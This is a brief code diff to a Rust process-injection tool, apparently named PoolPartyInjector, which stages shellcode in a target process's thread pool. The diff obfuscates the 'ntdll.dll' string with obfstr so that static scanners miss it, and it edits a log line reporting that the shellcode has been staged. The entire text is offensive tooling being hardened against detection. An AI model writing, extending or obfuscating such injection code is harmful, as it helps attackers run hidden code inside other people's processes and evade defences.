@@ -132,7 +132,7 @@ impl PoolPartyInjector {
             // 3. Insert into target's thread pool queue
 
             // For now, use simpler approach with TpSimpleTryPost
-            let ntdll = CString::new("ntdll.dll").unwrap();
+            let ntdll = CString::new(obfstr::obfstr!("ntdll.dll").to_string()).unwrap();
             let h_ntdll = GetModuleHandleA(ntdll.as_ptr());
             
             if h_ntdll.is_null() {
@@ -192,7 +192,7 @@ impl PoolPartyInjector {
 
             CloseHandle(h_process);
             
-            info!("[PoolParty] ✓ TP_WORK shellcode staged");
+            info!("[PoolParty]  TP_WORK shellcode staged");
             PoolPartyResult::Success
         }
     }
